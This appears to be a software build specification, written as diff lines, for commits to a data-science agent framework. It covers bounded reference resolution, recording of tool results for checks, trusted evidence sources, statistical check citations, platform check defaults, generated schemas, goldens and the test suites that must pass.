+Files: `src/ds_agents/engine/runtime.py` and `tests/engine/test_runtime_m5.py`, nothing else. Not touched: `_resolves` and
+`method_choice`, which pass to M5-3 at the pre-step's commit (M5-3 ruling 4); `_TIE_FIELDS`, which stays where it is (M5-2
+ruling 17 imports the private name, with a test that fails if it moves).
+
+#### 1. `resolve_refs(..., max_bytes=...)` (M5-2 ruling 11)
+
+- `class RefTooLarge(MissingRef)`, beside `MissingRef` (:215): a referenced blob is longer than the caller's `max_bytes`
+  and is never decoded. It is a `LookupError`, so every existing `except MissingRef` and `except LookupError` still holds.
+- `resolve_refs(value, *, ctx, inputs, max_bytes: int | None = None)` (:564-576) passes `max_bytes` through its recursion and
+  `_resolve_one` (:527-561) to `_walk` (:509-513).
+- `_walk`, given a path, reads the blob and raises `RefTooLarge` before `json.loads` when the blob is longer than `max_bytes`.
+  A bare reference returns the alias and reads nothing, as now; `$prereg` paths read no blob and are unaffected.
+- The tool step's call (:2201) passes no `max_bytes` and is unchanged.
+- Tests (`tests/engine/test_runtime_m5.py`): `resolve_refs` with `max_bytes=PROFILE_MAX_BYTES` on a `$steps` path into a blob
+  of `PROFILE_MAX_BYTES + 1` bytes that are not JSON raises `RefTooLarge` (decoding first would raise a JSON error instead);
+  the existing tool-step tests stay unchanged.
+- M5-2's base holds this commit (the pre-step sits on it), so M5-2 builds ruling 11's resolution and its test of the bound
+  (`checks_payload_too_large`) on it.
+
+#### 2. `tool_results` (M5-2 ruling 15)
+
+- `StepChecks.run` (:318-321) gains `tool_results: tuple[tuple[str, Sha256Str], ...] | None = None`.
+- `_Attempt` keeps, in call order, `(tool, sha256)` for each ok durable tool call of the attempt, fresh or replayed: the tool
+  name and the sha256 of the stored text, recorded where `digest_for_history` stores it (:1760-1763, beside `tool_texts`).
+  Both durable paths reach it: the tool path (:1653), except a tool step's own call, which returns before it (`model_reads`
+  is false there, :1651-1652), and the external-write path (:1758). It is kept per call, unlike `tool_texts`, which keys by
+  sha256. `prereg.deviate` and `ask_owner` are never durable calls (7.5) and add nothing: commit 3's `deviate`
+  (runtime.py:1882-1933 of its tree) returns its wrapped text at :1933, and a refusal goes through `journal_refusal`
+  (:1682-1693), an ok L0 journal row that never reaches `digest_for_history` (:1957-1973), as `ask_owner` returns at :1876.
+- `run_checks` passes `tool_results=tuple(...)` to `deps.checks.run` (:2068-2069) beside commit 3's
+  `deviations=self.approved()` (runtime.py:2265-2266 of its tree); both keywords stay.
+- The fake at :892 (`Checks.run`, :922 of commit 3's tree), whose `run` names every keyword, gains `tool_results` and records
+  it; commit 3 adds no other `StepChecks` fake. The M3b fakes (tests/engine/test_runtime.py:865,
+  tests/engine/test_native_turns.py:148) and the injection fake (tests/engine/test_runtime_m5_injection.py:280, its `run`
+  :287) take `**_` and are unchanged.
+- Tests: two `sandbox.exec` calls that return the same text pass two equal `(tool, sha256)` pairs in call order
+  (`tool_texts` keeps one entry per sha256, so a copy of it fails), and a re-drive that replays them passes the same tuple.
+- M5-2's base holds this commit (the delivery order); `repro.seeded` still gives `error` "not available" when `tool_results`
+  is None (M5-2 ruling 15; on a tool step, ruling 15's tool-step message instead).
+
+#### 3. Evidence sources from a trusted producer (M5-2's S7; amends 6.6)
+
+- `_Attempt.evidence` (:2025-2044) counts a bundle only from an `evidence.json` input whose binding source is a run input
+  (`run.<name>`) or an output of a plan step of kind `tool`. A bundle from any other step (an agent-run step, whose cell can
+  collect an `evidence.json`, `CollectKind`, tools/sandbox_tools.py:97-100) gives `evidence_unknown`, as an unknown bundle
+  does now. The item and provenance rules after it are unchanged.
+- Tests: an analyst-collected `evidence.json` with provenance `retrieved` gives `evidence_unknown`;
+  `test_an_evidence_source_resolves_through_an_evidence_json_input_and_never_to_generated_text` (:1596, a run input) passes
+  unchanged.
+- M5-2 needs no change: it reads `ResolvedSource.problem`.
+
+#### 4. What M5-2 ruling 18 needs from M5-R
+
+- Nothing new. Commit 3 stores each in-step deviation gate's `DeviationBody` with `field` and the real `proposed` (also under
+  `local_only`, where only the `*_withheld` flags and the fixed reason differ, 7.5; runtime.py:1913-1921 of its tree), and
+  approves a deviation only on `approve` with `decided_by` fullmatching `owner:[0-9]+` (Revision 13 N7; :1922, `_OWNER`
+  :232). The stored `proposed` is the `redact.scrub` copy its own `DeviationRef` holds (:1893, :1906). Ruling 18's
+  attempt scope is the builder's (M5-2 ruling 18); this commit adds nothing for it.
+
+#### 5. Not in this commit
+
+- `_resolves` and `method_choice` (M5-3's, from the pre-step's commit; M5-3 ruling 4).
+- An export of `_TIE_FIELDS`: M5-2 ruling 17 allows it, and M5-2 does not depend on it.
+- Anything for M5-2 ruling 12: M5-2 resolves `$prereg` against the overlay itself, with `resolve_refs`' addressing; it needs
+  only commit 3's 7.5 filling `deviations=`, which it does (`deviations=self.approved()`, runtime.py:2265-2266 of its tree).
+
+#### Tests that must pass
+
+- `tests/engine/test_runtime_m5.py` with the tests above; `tests/engine/test_runtime_m5_injection.py`, M3b's and M4b's
+  runtime suites (`tests/engine/test_runtime.py`, `tests/engine/test_native_turns.py`, `tests/engine/test_runtime_m4b.py`)
+  unchanged.
+- The hermetic suite (`uv run pytest -q`) and `uv run ruff check src tests`.
+
+#### What must not change
+
+- The tool step's `resolve_refs` call and every tool-step test; `json_at`; every existing `ResolvedSource` problem code and
+  its meaning for run-input bundles.
+- No journaled request, gate payload or event changes: `tool_results` reaches only the checks runner.
+- `_resolves`, `method_choice` and `_TIE_FIELDS`.
+
+### Build spec: the lead's pre-step for M5-2 and M5-3
+
+One commit by the lead, on M5-R's follow-up commit (on commit 3), before M5-2 and M5-3 branch (Revision 16, X1 and the delivery
+order, item 2). M5-2 and M5-3 branch from this commit. It implements Revision 16's M5-2 rulings 1 to 3, ruling 4's entry
+removal, ruling 5's registration, defaults and schemas, ruling 19's two functions, M5-2's N1, the `math.verify` test moves
+(ruling 2 (b); the lead's decision 3) and M5-3 ruling 1's registration tests. Line numbers are of 06b29f4 (wt_dc).
+
+Base: M5-R's follow-up commit, on commit 3 (the delivery order, item 2). The suite this commit keeps green includes both
+commits' tests. Both own only `engine/runtime.py` and its tests, so none of the files below should differ from 06b29f4. No
+commit-3 test reads exact `catalogue.checks` contents, an edited registry or a moved digest: `tests/engine/test_runtime_m5.py`
+and `tests/engine/test_runtime_m5_injection.py` build their catalogues in code with `checks={}` (test_runtime_m5.py:127 and
+:1450 of commit 3's tree; the M3b rig's default, tests/engine/test_runtime.py:208) and read no `skills/`, `cookbooks/` or
+`contracts/` file. Any commit-3 or follow-up test that did would be an N1-type edit, listed in the commit.
+
+Ownership: this commit edits only the files listed here. The `skills/**`, `cookbooks/math/derive_verify.md` and fixture lines
+are taken from M5-7 for these edits only (M5-2 ruling 1). `plan/catalogue.py` has no other M5a editor (X3); `checks/models.py`
+stays the lead's (W0c's) file. Anything else that turns red is a blocker, reported, not edited.
+
+#### 1. Shipped content
+
+1. `skills/stats.test_selection/checks/checks.yaml` (M5-2 rulings 2 (a) and 4).
+   - Add a `citation:` to each `kind: estimator` entry, `stat.two_sample_welch_t` (:14-19), `stat.two_sample_two_proportions`
+     (:20-25) and `stat.two_sample_mann_whitney_cliffs` (:26-31): one double-quoted ASCII scalar whose value is exactly the
+     methodologist's text below. The block is valid YAML for those values: a line break inside a double-quoted scalar folds to
+     one space, and the file may hold each on one line, as it holds its other citations. A citation check (2026-11-17)
+     matched ten of the eleven references to their records: Crossref for Welch 1947 (10.1093/biomet/34.1-2.28, whose title
+     reads "VARLANCES", an OCR slip; JSTOR's record, 10.2307/2332510, reads "Variances"), Hedges 1981
+     (10.3102/10769986006002107), Bonett 2008 (10.1037/1082-989X.13.2.99), Farrington & Manning 1990
+     (10.1002/sim.4780091208), Mann & Whitney 1947 (10.1214/aoms/1177730491), Cliff 1993 (10.1037/0033-2909.114.3.494),
+     Efron 1981 (10.2307/3314608) and Hodges & Lehmann 1963 (10.1214/aoms/1177704172); PubMed 9595617 for Newcombe 1998;
+     and, for Cochran 1954, whose end page (451) was inferred, Crossref 10.2307/3001616 (10(4), first page 417), zbMATH
+     Zbl 0059.12803 (417-451) and the next article of 10(4), Kimball's 10.2307/3001617, which starts at page 452.
+     Cochran's title prints the Greek chi; the scalar writes "chi-square". Mee 1984's issue (4) and end page (1176) stay
+     unverified: the letter has no DOI and no Crossref, PubMed or zbMATH record. Issue 4 rests on bracketing (PubMed's
+     issue-4 items include pages 1151-1158 and 1176-1180); the end page appears only in secondary sources, and a reference
+     list deposited with Crossref (10.1080/03610918.2011.592247) has an Anbar 1984 item at first page 1176, so the letter
+     may be page 1175 alone. The string keeps both until Biometrics 40(4)'s letters section is read on JSTOR.
+
+     ```yaml
+     stat.two_sample_welch_t:
+       citation: "Welch, B. L. (1947). The generalization of 'Student's' problem when several different population variances
+         are involved. Biometrika, 34(1-2), 28-35 (Welch t with Welch-Satterthwaite df and its t interval for the mean
+         difference); Hedges, L. V. (1981). Distribution theory for Glass's estimator of effect size and related estimators.
+         Journal of Educational Statistics, 6(2), 107-128 (exact small-sample correction J); Bonett, D. G. (2008). Confidence
+         intervals for standardized linear contrasts of means. Psychological Methods, 13(2), 99-109 (interval of the unpooled
+         standardized difference, hedges_g_star_s)"
+     stat.two_sample_two_proportions:
+       citation: "Newcombe, R. G. (1998). Interval estimation for the difference between independent proportions: comparison of
+         eleven methods. Statistics in Medicine, 17(8), 873-890 (hybrid score interval, method 10: ci_risk_difference); Mee,
+         R. W. (1984). Confidence bounds for the difference between two probabilities. Biometrics, 40(4), 1175-1176 (score
+         interval that inverts the pooled z test: ci_risk_difference_score); Farrington, C. P., & Manning, G. (1990). Test
+         statistics and sample size formulae for comparative binomial trials with null hypothesis of non-zero risk difference
+         or non-unity relative risk. Statistics in Medicine, 9(12), 1447-1454 (closed-form restricted MLE under a fixed
+         difference); Cochran, W. G. (1954). Some methods for strengthening the common chi-square tests. Biometrics, 10(4),
+         417-451 (Fisher's exact p when an expected count is below 5)"
+     stat.two_sample_mann_whitney_cliffs:
+       citation: "Mann, H. B., & Whitney, D. R. (1947). On a test of whether one of two random variables is stochastically
+         larger than the other. Annals of Mathematical Statistics, 18(1), 50-60 (U test); Cliff, N. (1993). Dominance
+         statistics: Ordinal analyses to answer ordinal questions. Psychological Bulletin, 114(3), 494-509 (Cliff's delta);
+         Efron, B. (1981). Nonparametric standard errors and confidence intervals. Canadian Journal of Statistics, 9(2),
+         139-158 (seeded percentile bootstrap interval for delta, each arm resampled separately); Hodges, J. L., & Lehmann,
+         E. L. (1963). Estimates of location based on rank tests. Annals of Mathematical Statistics, 34(2), 598-611 (shift
+         estimate)"
+     ```
+
+   - :28-29: `seed: "$run.seed"` moves from `args` into `binds`; `args` keeps `alpha`, `alternative` and `n_boot`.
+   - Delete `stat.method_matches_choice` (:38-43). `checks/hypothesis_checks.py` and `checks/test_hypothesis_checks.py` stay
+     (`test_hypothesis_checks.py:11` imports the function).
+2. `skills/math.verify/checks/checks.yaml` (ruling 2 (b)): in `math.verdicts_consistent`'s `binds`, `n_points: "$args.n_points"`
+   and `claims: "$args.claims"` (each comment may stay).
+3. `cookbooks/math/derive_verify.md` (ruling 2 (b)).
+   - :38 gains the args, so the line reads
+     `- {check: math.verdicts_consistent, on_fail: retry, args: {n_points: $params.n_points, claims: $params.claims}}`.
+   - :3 becomes `version: 1.4.1`.
+   - `changelog:` (:53) gains a first entry, `{version: 1.4.1, date: <the commit date>, note: "..."}`, whose note says the
+     acceptance entry passes `n_points` and `claims` as args and the `math.verify` registry binds them through `$args`
+     (M5a Revision 16, M5-2 ruling 2 (b)). The goldens' `version_min: 1.4.0` (`goldens/trap_huge_bound.yaml:3`) still holds.
+4. `skills/math.verify/checks/test_math_fixes.py` (ruling 2 (b); the lead's decision 3). Each assertion keeps its intent:
+   the check reads the values the plan gate froze, so each now asserts both halves of the binding.
+   - :72-73, `test_2_registry_binds_the_approved_claims`: asserts `'claims: "$args.claims"'` in the pack's `checks.yaml`, and
+     that the `math.verdicts_consistent` entry of `COOKBOOK` (:19)'s first step's `acceptance` has
+     `args["claims"] == "$params.claims"` (front matter parsed with `yaml`, as :240 does).
+   - :243, in `test_19_the_plan_locks_claims_and_n_points`: `reg["math.verdicts_consistent"]["binds"]["n_points"] ==
+     "$args.n_points"`, and the same cookbook entry has `args["n_points"] == "$params.n_points"` (`front` is parsed at :240).
+     This second literal is not named in the lead's decision; ruling 3's "any other test literal these bytes move" covers it.
+5. `skills/ml.validation_design/checks/checks.yaml` (ruling 2 (c)).
+   - :10 becomes `skip_when: "args.time_column is null and artifact.profile.time_index.present == false"`.
+   - :29 becomes `skip_when: "args.label_time_column is null"`.
+
+No pack's `SKILL.md` changes and no pack's version moves (ruling 2 (d)).
+
+#### 2. Fixtures (M5-2 ruling 3)
+
+Under `tests/fixtures/cookbooks/`:
+
+6. `basic/skills/demo.picking/checks/checks.yaml`: a `citation:` on `demo.check_one`, `demo.check_two` and `demo.check_three`.
+   New `basic/skills/demo.picking/checks/demo.py`: a module docstring saying it is a fixture stub, and `check_one`,
+   `check_two` and `check_three` defined (no kernel runs them in M5a).
+7. `compile/skills/cmp.core/checks/checks.yaml`: a `citation:` on `cmp.ok`, `cmp.soft` and `cmp.plain`. New
+   `compile/skills/cmp.core/checks/cmp.py` defining `ok`, `soft` and `plain`.
+8. `cookbook_cli/skills/cli.pick/checks/checks.yaml`: a `citation:` on `cli.plain`. New
+   `cookbook_cli/skills/cli.pick/checks/cli.py` defining `plain`.
+
+No fixture `SKILL.md`, table, template or cookbook changes.
+
+#### 3. Shared modules
+
+9. `src/ds_agents/checks/models.py` (M5-2 rulings 5 and 19). The module stays pure: it imports `plan.ir`, `plan.canonical`
+   and the standard library only.
+   - The defaults mapping: each id of 6.4's table to `(on_fail_default, blocking_default)`. Gate, true:
+     `report.prereg_adherence`, `schema.scheme_matches_choice`, `stat.prereg_followed`. Warn, false: `repro.seeded`. Retry,
+     true: the other nine. It is `PLATFORM_CHECK_DEFAULTS: Mapping[str, tuple[OnFail, bool]]` (the lead's name), read-only,
+     beside `PLATFORM_CHECK_IDS`.
+   - `unlocked_paths(p: Preregistration) -> frozenset[str]`: the paths of `deviation_paths`' grammar whose value holds, at any
+     depth, a string that fully matches `_STEPS_REF` (the paths `deviation_paths` drops).
+   - `drop_paths(projection: dict[str, Json], paths: Iterable[str]) -> dict[str, Json]`: a new dict without each path: a
+     top-level key, `locked.<k>`, or key `f` of the hypothesis whose `id` is `<id>` for `hypotheses.<id>.<f>`; an emptied
+     `locked` stays `{}`. Pure; its input is unchanged.
+   - `__all__` and the module docstring's contract lines gain the three names.
+10. `src/ds_agents/plan/catalogue.py` (ruling 5; X3). It imports only `ds_agents.checks.models` beyond what it imports now,
+    never an `engine` module (runtime.py:131 imports `plan.catalogue`).
+    - A loaded pack that declares an id of `PLATFORM_CHECK_IDS` is left out with L014 at `skills/<pack>/checks/checks.yaml`,
+      a message that names the id, like the two-pack L014 beside it (:91-99).
+    - `Catalogue.checks` holds, beside the kept packs' checks, `CheckInfo(id=i, pack="platform", on_fail_default=...,
+      blocking_default=...)` for each `i` of `PLATFORM_CHECK_IDS`, from the defaults mapping, for every catalogue the loader
+      builds, fixture roots included. `CheckInfo` itself is unchanged (`entry` is M5-2's, 6.2).
+    - The module docstring's contract lines (:10 names L014's one reason today) gain the second L014 reason and the
+      registration.
+
+#### 4. Generated schemas (ruling 5)
+
+11. `contracts/schemas/check_result.v1.json`, `checks_report.v1.json` and `step_claims.v1.json`: `CheckResult`,
+    `ChecksReport` and `StepClaims`'s `model_json_schema()`, serialised as tests/plan/test_schemas.py's `serialise` does
+    (`json.dumps(indent=2, sort_keys=True, ensure_ascii=True) + "\n"`), written with `DSA_WRITE_SCHEMAS=1`. They are added to
+    the real tree's `catalogue.schema_ids`; no cookbook names them and no test asserts the real tree's exact set
+    (tests/plan/test_catalogue_real_tree.py reads only named ids). `check_entry.v1.json` is M5-2's.
+
+#### 5. Goldens (ruling 3)
+
+12. `contracts/golden/content_digests.v1.json`, the pack case only: `files` gains `checks/demo.py` and the new
+    `checks/checks.yaml` text; `file_sha256`, `digest_input`, `jcs`, `digest` and every `changed_digest` entry are
+    recomputed independently of `ds_agents`, as M3a did (its `source`: an independent RFC 8785 implementation and sha256,
+    checked against `plan.canonical.digest`); `ignored_files` stays.
+13. `contracts/golden/compile.v1.json`: regenerated once on the edited compile fixture. The same 13 cases and statuses; only
+    `digest` values move, each reviewed in the diff.
+14. Any other golden or test literal these bytes move (a pinned pack or cookbook digest under `tests/`, `cookbooks/` or
+    `contracts/golden/`): edited in this commit, each listed with its reason.
+
+#### 6. Tests
+
+15. `tests/test_checks_models_w0c.py` (new tests, as 51cb988 added its own):
+    - the defaults mapping's keys equal `PLATFORM_CHECK_IDS`, and its values are 6.4's as listed in item 9;
+    - `unlocked_paths(p)` together with `deviation_paths(p)` minus "alpha" is the projection's whole path set; on a block
+      whose `cv_scheme` holds a `$steps` reference, `unlocked_paths` is `{"cv_scheme"}`; `drop_paths` removes a top-level
+      key, a `locked.<k>` (an emptied `locked` stays `{}`) and a hypothesis's field, and leaves its input unchanged;
+    - the three schema files are byte-equal to their generated text, on the pattern of tests/plan/test_schemas.py:39-52.
+16. `tests/plan/test_loader.py` (N1 and ruling 3; no other line):
+    - `COVERED` (:2208-2215) gains `"checks/demo.py"` after `"checks/checks.yaml"`;
+    - :3040, :3090, :3098, :3120-3127, :3128 and :3134 compare the pack entries,
+      `{k: v for k, v in catalogue.checks.items() if v.pack != "platform"}`, where they compared `catalogue.checks`;
+    - `test_the_basic_content_root_loads_whole` (:3033) gains one assertion: the platform entries are exactly
+      `PLATFORM_CHECK_IDS`, each with pack "platform" and 6.4's defaults written out;
+    - one new test: a fixture pack that declares `report.numbers_traced` is left out with L014 at its `checks.yaml`, and the
+      platform entry stays (13's M5-2 acceptance item, proven where its code lands).
+17. `tests/plan/test_catalogue_real_tree.py` (M5-3 ruling 1's tests for the registration): over the real tree, no issue has
+    code L014; `catalogue.checks["stat.method_matches_choice"].pack == "platform"`; `catalogue.checks["stat.prereg_followed"]`
+    has `on_fail_default` "gate" and `blocking_default` true.
+18. Any other test the suite shows red: edited only by the N1 rule (the pack entries in place of `catalogue.checks`), each
+    listed in the commit; none weakened.
+
+#### Tests that must pass
+
+- The hermetic suite (`uv run pytest -q`), commit 3's and the follow-up's tests included (see Base): in particular `tests/plan`
+  (loader, compiler and the compile golden, the real-tree catalogue, schemas, determinism), `tests/test_cookbook_content.py`,
+  `tests/test_cli_cookbook.py` and `tests/test_checks_models_w0c.py`, each unchanged except the lines above.
+- The pack tests (`uv run pytest -q skills`, with the checks extra): `stats.test_selection`'s, `math.verify`'s
+  (`test_math_fixes.py`, `test_math_goldens.py`) and `ml.validation_design`'s.
+- `uv run ruff check src tests`.
+
+#### What must not change
+
+- No `SKILL.md` byte, shipped or fixture, and no pack version (ruling 2 (d)).
+- No assertion is weakened. Each moved assertion keeps its intent, and the commit lists its old and new text.
+- `plan/skills.py`, `plan/compiler.py`, `plan/validator.py`, `engine/**` and `checks/__init__.py` (empty) are untouched; so
+  are `checks/hypothesis_checks.py`, its test, the cookbooks other than `math/derive_verify.md`, the cookbook goldens and the
+  charters.
+- `checks/models.py` stays pure; its purity and import tests (tests/test_checks_models_w0c.py:204-208) pass unchanged.
+- M3a's exact-issue tests (`CHECK_ERRORS`, :2790-2804, :2921-2940, :3143-3149) and the six exact `schema_ids` assertions
+  (:3044, :3091, :3172, :3195, :3664, :3674) are unchanged; no catalogue constant is added for runtime schema ids (X3).
+- `compile.v1.json` keeps its 13 cases and their statuses.
